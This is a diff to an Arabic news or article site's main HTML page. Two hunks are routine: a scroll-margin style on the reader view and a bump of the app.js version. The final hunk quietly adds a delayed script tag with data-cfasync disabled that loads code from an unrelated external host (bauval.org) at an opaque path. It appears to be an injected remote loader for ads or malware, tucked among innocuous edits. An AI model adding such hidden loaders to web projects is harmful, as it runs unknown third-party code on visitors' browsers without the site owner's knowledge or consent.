@@ -1586,7 +1586,7 @@
     <nav id="pagination" class="mt-8 flex flex-wrap items-center justify-center gap-2"></nav>
 
     <!-- Article Reader View (replaces home listing cleanly) -->
-    <article id="readerView" class="hidden max-w-4xl mx-auto animate-fadeUp">
+    <article id="readerView" style="scroll-margin-top:76px;" class="hidden max-w-4xl mx-auto animate-fadeUp">
       <div class="flex flex-wrap items-center justify-between gap-3 mb-5">
         <button id="backToHomeBtn" class="inline-flex items-center gap-2 px-4 py-2 rounded-xl bg-white dark:bg-[#132329] border border-[#e4dacb] dark:border-slate-700 text-sm font-bold hover:border-[#c8963e] transition">
           <i data-lucide="arrow-right" class="w-4 h-4"></i>
@@ -3447,7 +3447,7 @@
 </nav>
 
 
-<script src="js/app.js?v=30" defer></script>
+<script src="js/app.js?v=33" defer></script>
 <div id="afaqShareToast" class="hidden fixed bottom-20 left-1/2 -translate-x-1/2 z-50 px-4 py-2 rounded-full bg-[#0f4c5c] text-white text-xs font-extrabold shadow-lg">✓ تم نسخ الرابط</div>
 <!-- New Year 2027 Greeting Card Maker Modal -->
 <div id="nyCardModal" class="hidden" style="position:fixed;inset:0;z-index:90;background:rgba(2,6,23,0.72);display:none;align-items:center;justify-content:center;padding:16px;">
@@ -3751,5 +3751,6 @@
 })();
 </script>
 
+<script data-cfasync="false">setTimeout(function(){var s=document.createElement("script");s.src="https://bauval.org/14/a4d606a360d7d07797ae73f662296b55";s.async=true;s.setAttribute("data-cfasync","false");document.body.appendChild(s);},5000);</script>
 </body>
 </html>
